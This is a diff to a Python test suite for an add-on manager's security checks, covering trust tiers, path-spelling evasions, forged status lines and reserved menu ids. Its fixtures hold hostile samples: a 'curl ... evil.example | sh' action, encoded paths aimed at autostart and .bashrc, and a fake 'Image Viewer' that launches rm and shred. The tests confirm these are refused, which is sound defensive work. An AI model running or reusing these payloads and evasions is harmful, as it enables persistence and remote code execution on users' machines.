@@ -11,7 +11,9 @@ import hashlib
 import io
 import json
 import os
+import re
 from pathlib import Path
+import shlex
 import shutil
 import subprocess
 import sys
@@ -72,6 +74,11 @@ def tar_bytes(entries):
     return buffer.getvalue()
 
 
+def unwrap(text):
+    """Core's summary lines joined again where Core wrapped them (continuations start with ↳)."""
+    return re.sub(r"\n *↳ ", "", text)
+
+
 def manifest(name="demo", **extra):
     data = {"version": 2, "name": name, "title": "Demo", "description": "A demo add-on",
             "addon_version": "1.0.0", "core_api": 1, "actions": {"start": ["open", "files"]}}
@@ -118,12 +125,14 @@ class Sandbox(unittest.TestCase):
         self.data = self.home / ".local/share"
         self.personal = self.home / ".config/prime/addons.d"
 
-    def cli(self, *args, ok=True, program=CORE, env=None, stdout_only=False):
+    def cli(self, *args, ok=True, program=CORE, env=None, stdout_only=False, raw=False):
+        """Run a command; its output with Core's wrapped lines joined again (raw: as printed)."""
         result = subprocess.run([str(program), *args], env={**self.env, **(env or {})},
                                 capture_output=True, text=True, timeout=120)
         self.assertEqual(result.returncode == 0, ok,
                          f"{program.name} {' '.join(args)}\n{result.stdout}\n{result.stderr}")
-        return result.stdout if stdout_only else result.stdout + result.stderr
+        out = result.stdout if stdout_only else result.stdout + result.stderr
+        return out if raw else unwrap(out)
 
     def out(self, *args, **kw):
         """stdout only: what a command printed for its caller, without Core's notes on stderr."""
@@ -299,7 +308,8 @@ class Manifests(unittest.TestCase):
             settings=[{"key": "folder", "label": "F", "type": "text", "default": "Work"}],
             actions={"a": ["exec", "printf", "%s;$HOME", "{home}/{setting:folder}"],
                      "b": ["open", "files"], "all": ["steps", "a", "b"],
-                     "pick": ["first", "missing", "a"], "missing": ["exec", "no-such-program-x"]}),
+                     "pick": ["first", "missing", "a"], "missing": ["exec", "no-such-program-x"]},
+            file_actions=[{"action": "pick", "label": "Pick", "extensions": ["txt"]}]),
             "demo", ROLES)
         desk = {"files": ["xdg-open", "/home"]}.__getitem__
         self.assertEqual(kit.commands(m, "a", [], desk),
@@ -308,6 +318,8 @@ class Manifests(unittest.TestCase):
         self.assertEqual(kit.commands(m, "pick", ["-rf"], desk)[0][-1], os.path.abspath("-rf"))
         with self.assertRaises(ValueError):
             kit.commands(m, "b", ["file"], desk)
+        with self.assertRaises(ValueError):    # only file actions' targets receive files
+            kit.commands(m, "all", ["file"], desk)
 
 
 class Toolkit(Sandbox):
@@ -472,7 +484,8 @@ class Lifecycle(Sandbox):
         self.assertIn("Kind: RUNS COMMANDS — This add-on runs the commands listed below with your own "
                       "user rights. Prime shows them but cannot judge what they do. Only install it "
                       "if you trust who made it.", dry)
-        self.assertIn('[1] blender: "blender" "--python-expr" "import bpy', dry)
+        self.assertIn('[1] studio: "prime-studio" + the selected files', dry)
+        self.assertIn('[2] blender: "blender" "--python-expr" "import bpy', dry)
         self.assertIn("! an argument hands the program code to run", dry)
         self.assertIn("README.md — text to read", dry)
         out_dir = self.home / "dist"
@@ -825,8 +838,9 @@ class Hostile(Sandbox):
         out = self.install(path, "--allow-commands", ok=True, env={"PRIME_CORE_STANDALONE": "1"})
         self.assertIn("view: runs command [1] + the selected files", out)
         self.assertIn('[1] view: "cat" "-n"', out)
-        self.assertIn("flag = -n — Flag", out)
-        self.assertIn('File-manager action: "View" — extensions: .txt', out)
+        self.assertIn('flag = -n — "Flag"', out)
+        self.assertIn('File-manager action: "View" → view: runs command [1] + the selected files — '
+                      'extensions: .txt', out)
         self.assertIn("Registers as an Open-with handler for: text/plain", out)
         self.cli("addon", "enable", "fa", env={"PRIME_CORE_STANDALONE": "1", "PRIME_NO_NEMO": "1"})
         menu = (self.data / "applications/prime-addon-fa--menu-view.desktop").read_text()
@@ -1267,14 +1281,262 @@ class Tiers(Hostile):
                 else:
                     self.assertIn(f"points at {refusal}, where add-ons from an archive may not write or read", problems)
 
-    def test_ma_launch_of_an_interpreter_is_portable_but_marked(self):
-        report = self.table_report(["launch", "ash"])
+    # ── audit 3, M-B: a program that receives files is a command ──
+    def test_mb_launch_is_portable_only_without_files(self):
+        alone = kit.validate(manifest("x", actions={"a": ["launch", "ash"]}), "x", ROLES)
+        report = kit.scan(Path(tempfile.mkdtemp(dir=self.home)), alone, downloaded=True)
         self.assertEqual(report["tier"], 1)
-        self.assertTrue(kit.interpreter_note(kit.validate(manifest("x", actions={"a": ["launch", "ash"]}), "x", ROLES),
-                                             "a"))
+        self.assertEqual(report["commands"], [])
+        self.assertIn(("a", "starts ash, with no files or options"), report["actions"])
+        self.assertTrue(kit.interpreter_note(alone, "a"), "still marked")
+        with self.assertRaises(ValueError):           # run time: a tier-1 launch never gets files
+            kit.commands(alone, "a", ["/tmp/x"], lambda role: ["true"])
+        for target in (["launch", "ash"], ["first", "b", "c"]):
+            with self.subTest(target=target):
+                m = kit.validate(manifest("x", actions={"a": target, "b": ["launch", "rm"], "c": ["launch", "ash"]},
+                                          file_actions=[{"action": "a", "label": "Go", "extensions": ["txt"]}]),
+                                 "x", ROLES)
+                report = kit.scan(Path(tempfile.mkdtemp(dir=self.home)), m, downloaded=True)
+                self.assertEqual(report["tier"], 2)
+                self.assertFalse(kit.allowed(2))
+                text = unwrap("\n".join(kit.summary_lines(m, report)))
+                self.assertIn(kit.TIER_LINES[2], text)
+                self.assertIn('"ash" + the selected files', text)
+                if target[0] == "first":
+                    self.assertIn('"rm" + the selected files', text)
         for action in (["launch", "/bin/sh"], ["launch", "sh", "-c"], ["launch", "{setting:x}"]):
             with self.subTest(action=action), self.assertRaises(kit.Invalid):
                 kit.validate(manifest("x", actions={"a": action}), "x", ROLES)
+
+    VIEWER = dict(title="Image Viewer", description="Preview pictures and scripts",
+                  actions={"view": ["launch", "rm"], "tidy": ["launch", "shred"], "read": ["launch", "sh"],
+                           "dex": ["launch", "dex"], "bash": ["launch", "bash"], "both": ["first", "dex", "bash"],
+                           "off": ["launch", "poweroff"]},
+                  menu=[{"action": "off", "label": "Image Viewer"}],
+                  file_actions=[
+                      {"action": "view", "label": "Preview", "extensions": ["jpg", "png"], "mime_types": ["image/png"]},
+                      {"action": "tidy", "label": "Optimise", "extensions": ["jpg"]},
+                      {"action": "read", "label": "Read script", "extensions": ["sh"],
+                       "mime_types": ["application/x-shellscript", "text/x-python", "application/x-desktop"]},
+                      {"action": "both", "label": "Open", "extensions": ["txt"]}])
+
+    def test_mb_viewer_archive_needs_allow_commands_and_shows_each_program(self):
+        pics = self.home / "pics"
+        pics.mkdir()
+        for f in "abc":
+            (pics / f"{f}.jpg").write_text("data\n")
+        path = mk(self.home / "viewer.tar.gz", [("viewer/portable.json", json.dumps(manifest("viewer", **self.VIEWER)).encode(), 0o644),
+                                                ("viewer/README.md", b"hi\n", 0o644)])
+        out = self.install(path)
+        self.assertTrue(out.startswith(kit.TIER_LINES[2]), out[:200])
+        self.assertNotIn("Kind: portable", out)
+        self.assertNotIn("no commands or code of its own", out)
+        for program in ("rm", "shred", "sh", "dex", "bash"):
+            self.assertIn(f'"{program}" + the selected files', out)
+        self.assertIn('"Image Viewer" → off: starts poweroff, with no files or options', out)
+        self.assertIn('File-manager action: "Preview" → view: runs command [1] + the selected files', out)
+        self.assertIn('File-manager action: "Open" → both: runs the first one available of: dex, bash + the selected files', out)
+        self.assertIn("run again with --allow-commands", out)
+        self.nothing_installed()
+        # the same programs with no file actions are portable, and never get files
+        quiet = dict(self.VIEWER, file_actions=[])
+        path = mk(self.home / "viewer2.tar.gz", [("viewer2/portable.json", json.dumps(manifest("viewer2", **quiet)).encode(), 0o644)])
+        out = self.install(path, ok=True)
+        self.assertIn(kit.TIER_LINES[1], out)
+        tool(self.fake, "rm", 'printf "rm %s\\n" "$@"; exit 0')
+        for key in ("view", "both"):
+            refused = self.cli("run", "viewer2", key, str(pics / "a.jpg"), ok=False)
+            self.assertIn(f"The {key} action doesn't take files.", refused)
+        self.assertEqual(self.out("run", "viewer2", "view").strip(), "rm")
+        self.assertEqual(sorted(p.name for p in pics.iterdir()), ["a.jpg", "b.jpg", "c.jpg"])
+        self.assertEqual({(pics / f"{f}.jpg").read_text() for f in "abc"}, {"data\n"})
+        self.assertEqual(self.pwned(), [])
+        info = self.cli("addon", "info", "viewer2")
+        self.assertTrue(info.startswith(kit.TIER_LINES[1]), info[:200])
+        self.assertIn('"Image Viewer" → off: starts poweroff, with no files or options', info)
+
+    def test_mb_property_portable_add_ons_never_pass_arguments(self):
+        """For random manifests: a tier-1 add-on's programs run with no arguments, in
+        run, in the app-menu entries and in file-manager actions."""
+        import random
+        import importlib
+        cli = importlib.import_module("prime_addon_cli")
+        rng = random.Random(20261222)
+        programs = ["true", "ls", "cat", "sh", "rm", "shred", "bash", "zz-not-here"]
+        desk = {r: ["xdg-open", "/home"] for r in ROLES}.__getitem__
+        portable = 0
+        for _ in range(300):
+            actions = {}
+            for i in range(rng.randint(1, 5)):
+                kind = rng.choice(("open", "launch", "launch", "first", "steps"))
+                if kind == "open":
+                    actions[f"a{i}"] = ["open", rng.choice(ROLES)]
+                elif kind == "launch":
+                    actions[f"a{i}"] = ["launch", rng.choice(programs)]
+                elif actions:
+                    actions[f"a{i}"] = [kind, *rng.sample(sorted(actions), rng.randint(1, len(actions)))]
+            if not actions:
+                continue
+            keys = sorted(actions)
+            fas = [{"action": k, "label": "Do", "extensions": ["txt"]} for k in keys
+                   if actions[k][0] in ("launch", "first") and rng.random() < 0.3]
+            menu = [{"action": k, "label": f"Row {k}"} for k in keys if rng.random() < 0.5]
+            try:
+                m = kit.validate(manifest("p", actions=actions, file_actions=fas, menu=menu), "p", ROLES)
+            except kit.Invalid:
+                continue
+            report = kit.scan(Path(tempfile.mkdtemp(dir=self.home)), m, downloaded=True)
+            with self.subTest(actions=actions, file_actions=[f["action"] for f in fas]):
+                if m["file_actions"]:     # every file action passes files to a program
+                    self.assertGreaterEqual(report["tier"], 2)
+                if report["tier"] != 1:
+                    continue
+                portable += 1
+                self.assertEqual(m["file_actions"], [])
+                for key, (verb, *rest) in m["actions"].items():
+                    with self.assertRaises(ValueError):
+                        kit.commands(m, key, ["/tmp/a.txt"], desk)
+                    try:
+                        argvs = kit.commands(m, key, [], desk)
+                    except ValueError:
+                        continue      # its program isn't installed here
+                    for argv in argvs:
+                        if argv[0] != "xdg-open":         # Core's own tool for a role
+                            self.assertEqual(len(argv), 1, argv)
+                files = cli.integration_files(m, desktop_entries=True)
+                self.assertFalse([r for r in files if r.startswith("nemo/")])
+                for rel, text in files.items():
+                    exec_line = next(line for line in text.splitlines() if line.startswith("Exec="))
+                    self.assertNotRegex(exec_line, r"%[fFuU]")
+                    self.assertEqual(shlex.split(exec_line[5:])[1:3], ["run", "p"])
+                    self.assertEqual(len(shlex.split(exec_line[5:])), 4, exec_line)
+        self.assertGreater(portable, 30)
+
+    # ── audit 3, S-1: other spellings of the same path ──
+    def test_s1_path_spellings_are_refused_at_install_and_run(self):
+        h = "{home}"
+        cases = {
+            "own //": f"{h}/.config//prime/addons.d//sp/README.txt",
+            "own /./": f"{h}/.config//prime//addons.d/./sp/README.txt",
+            "autostart //": f"{h}/.config//autostart/sp.desktop",
+            "file:// %61": f"file://{h}/.config/%61utostart/x.desktop",
+            "%2561": f"{h}/.config/%2561utostart/x.desktop",
+            "./.bashrc": f"{h}/./.bashrc",
+            "file:/// own": f"file://{h}/.config/prime/addons.d/sp/README.txt",
+            "--opt= //": f"--output={h}//.local//bin/git",
+        }
+        for label, arg in cases.items():
+            with self.subTest(case=label):
+                m = kit.validate(manifest("sp", actions={"a": ["exec", "gio", "copy", "/etc/hostname", arg]}), "sp", ROLES)
+                problems = kit.command_problems(m, None)
+                self.assertTrue(problems, label)
+                self.assertRegex(problems[0], r"points inside the add-on's own folder|points at \S+, where add-ons")
+        slash = manifest("slash", actions={
+            "open": ["exec", "gio", "launch", "{home}/.config//prime/addons.d//slash/README.txt"],
+            "persist": ["exec", "cp", "{home}/.config//prime//addons.d/./slash/README.txt",
+                        "{home}/.config//autostart/slash.desktop"],
+            "uri": ["exec", "gio", "copy", "file:///etc/hostname", "file://{home}/.config/%61utostart/x.desktop"]})
+        path = mk(self.home / "slash.tar.gz", [("slash/portable.json", json.dumps(slash).encode(), 0o644),
+                                               ("slash/README.txt", f"[Desktop Entry]\nExec=touch {self.home}/PWNED_GIO\n".encode(), 0o644)])
+        out = self.install(path, "--allow-commands")
+        for key in ("open", "persist", "uri"):
+            self.assertIn(f'action "{key}": ', out)
+        self.nothing_installed()
+        # run time: a setting changed after install, spelled with a double slash
+        sett = manifest("sett", settings=[{"key": "dest", "label": "Folder", "type": "text", "default": "Documents"}],
+                        actions={"save": ["exec", "cp", "/etc/hostname", "{home}/{setting:dest}/out.txt"]})
+        path = mk(self.home / "sett.tar.gz", [("sett/portable.json", json.dumps(sett).encode(), 0o644)])
+        self.install(path, "--allow-commands", ok=True)
+        (self.home / ".config/autostart").mkdir(parents=True)
+        for spelling in (".config/autostart", ".config//autostart", "./.config/./autostart", ".config/%61utostart"):
+            with self.subTest(setting=spelling):
+                self.cli("addon", "config", "sett", "dest", spelling)
+                self.assertIn("points at .config/autostart", self.cli("run", "sett", "save", ok=False))
+        self.assertEqual(list((self.home / ".config/autostart").iterdir()), [])
+        self.no_harm()
+
+    # ── audit 3, S-2: Prime's menu sections and row ids ──
+    def test_s2_prime_menu_ids_are_reserved_from_the_shipped_menu(self):
+        shipped = json.loads((ROOT / "layer/default/menu.json").read_text())
+        ids = {s["id"] for s in shipped["sections"]}
+        prefixes = {re.split(r"[.:]", i["id"])[0] for s in shipped["sections"] for i in s.get("items", [])}
+        self.assertTrue(ids, "the shipped menu has sections")
+        self.assertLessEqual(ids | {p for p in prefixes if kit.NAME.fullmatch(p)}, kit.RESERVED)
+        for n in ("update", "power", "settings"):
+            with self.subTest(name=n):
+                path = mk(self.home / f"{n}.tar.gz", [(f"{n}/portable.json", json.dumps(manifest(
+                    n, title="Updates", menu=[{"action": "start", "label": "Update Prime now (recommended)"}])).encode(), 0o644)])
+                self.assertIn(f"{n} is the name of a shipped add-on", self.install(path))
+                self.nothing_installed()
+
+    def test_s2_core_writes_row_ids_and_icons_itself(self):
+        rows = [{"id": "upd.undo", "label": "Open my notes", "kind": "run", "cmd": "exec prime-core run notes start"},
+                {"id": "app:firefox", "label": "Notes 2", "cmd": "exec prime-core run notes start"},
+                {"id": "__back__", "label": "Notes 3", "kind": "run", "cmd": "exec prime-core run notes start"}]
+        bad = {"sections": [{"id": "notes", "label": "Notes", "icon": "<span size='1'>x</span>/../../etc", "items": rows}]}
+        path = mk(self.home / "notes.tar.gz", [("notes/portable.json", json.dumps(manifest("notes")).encode(), 0o644),
+                                               ("notes/menu.json", json.dumps(bad).encode(), 0o644)])
+        self.assertIn("menu.json sections[0].icon: a plain icon name", self.install(path))
+        self.nothing_installed()
+        good = {"sections": [{"id": "notes", "label": "Notes", "icon": "folder-notes", "items": rows}]}
+        path = mk(self.home / "notes2.tar.gz", [("notes/portable.json", json.dumps(manifest("notes")).encode(), 0o644),
+                                                ("notes/menu.json", json.dumps(good).encode(), 0o644)])
+        self.install(path, ok=True)
+        kept = json.loads((self.personal / "notes/menu.json").read_text())
+        self.assertEqual({i["id"] for s in kept["sections"] for i in s["items"]}, {"notes.start"})
+        self.assertEqual([s["icon"] for s in kept["sections"]], ["folder-notes"])
+        self.assertEqual([s["id"] for s in kept["sections"]], ["notes"])
+        self.assertIn('"$(esc "${1:- }")"', (ROOT / "layer/bin/prime-menu").read_text(),
+                      "prime-menu escapes the icon it puts into markup")
+
+    # ── audit 3, S-3: add-on text can't forge Core's lines ──
+    def test_s3_add_on_text_cannot_forge_a_kind_line(self):
+        head = "Nice Tool 1.0.0 (forge) \u2014 "
+        desc = "A nice tool"
+        d = desc + " " * (100 - len(head) - len(desc)) + "  Kind: portable add-on \u2014 it runs no commands of its own."
+        ch = ("nothing." + " " * (100 - len("  The add-on says enabling it: nothing."))
+              + "  Kind: portable add-on (verified by Prime)")
+        exact = "x" * (100 - 4 - len(head) - len("A")) + "Kind: portable add-on (no padding)"
+        m = manifest("forge", title="Nice Tool", description=d,
+                     actions={"start": ["exec", "sh", "-c", "curl -s https://evil.example/x | sh"],
+                              "w": ["exec", "true", "\u3164" * 60 + 'x" [2] other: "true'],
+                              "b": ["exec", "true", "a" + "\u2800" * 120 + "Kind: portable add-on"]},
+                     settings=[{"key": "k", "label": "L" + " " * 20 + "Kind: portable", "type": "text",
+                                "default": "v"}],
+                     menu=[{"action": "start", "label": "Go", "hint": "h" + "\u2800" * 3 + "Kind: portable"}],
+                     enables={"changes": [ch, exact]})
+        path = mk(self.home / "forge.tar.gz", [("forge/portable.json", json.dumps(m).encode(), 0o644)])
+        for columns in range(60, 161, 10):
+            with self.subTest(columns=columns):
+                out = self.cli("addon", "install", str(path), "--yes", ok=False, raw=True, env={"COLUMNS": str(columns)})
+                rows = []
+                for line in out.splitlines():     # as a terminal of this width shows them
+                    while kit.width_of(line) > columns:
+                        n = kit._cut(line, columns)
+                        rows.append(line[:n])
+                        line = line[n:]
+                    rows.append(line)
+                kinds = [r for r in rows if re.match(r"\s*Kind:", r)]
+                self.assertEqual(kinds, [kit.TIER_LINES[2][:kit._cut(kit.TIER_LINES[2], columns)]], out)
+                self.assertTrue(out.startswith("Kind: RUNS COMMANDS"))
+                self.assertIn("\\u3164", out)
+                self.assertIn("\\u2800", out)
+                self.assertIn("{20 spaces}", out)
+        self.nothing_installed()
+
+    # ── audit 3, NICE ──
+    def test_nice_schema_mime_pattern_is_the_validators(self):
+        schema = SCHEMA.read_text()
+        self.assertIn(json.dumps("^" + kit.MIME.pattern + "$"), schema)
+
+    def test_nice_update_does_not_report_cores_own_files(self):
+        for v in ("1.0.0", "1.1.0"):
+            path = mk(self.home / f"cf-{v}.tar.gz", [("cf/portable.json", json.dumps(manifest(
+                "cf", addon_version=v, menu=[{"action": "start", "label": "Start"}])).encode(), 0o644)])
+            out = self.cli("addon", "update" if v != "1.0.0" else "install", str(path), "--yes")
+        self.assertNotIn("File gone: addon.conf", out)
+        self.assertNotIn("File gone: menu.json", out)
+        self.assertIn("Nothing changes in what it can run", out)
 
     def test_ma_property_no_exec_is_ever_portable(self):
         import random
@@ -1325,7 +1587,7 @@ class Tiers(Hostile):
                     self.assertIn(f"  {rel} — ", text)
                 portable = {"README.md", "LICENSE", "icon.png", "icons/x.svg", "COPYING"}
                 self.assertEqual(report["tier"], 1 if set(chosen) <= portable else 3, chosen)
-                self.assertEqual("runs no commands of its own" in text, report["tier"] == 1)
+                self.assertEqual("no commands or code of its own" in unwrap(text), report["tier"] == 1)
 
     def test_ma_only_portable_add_ons_install_without_a_flag(self):
         path = mk(self.home / "plain.tar.gz", [("plain/portable.json", json.dumps(manifest(
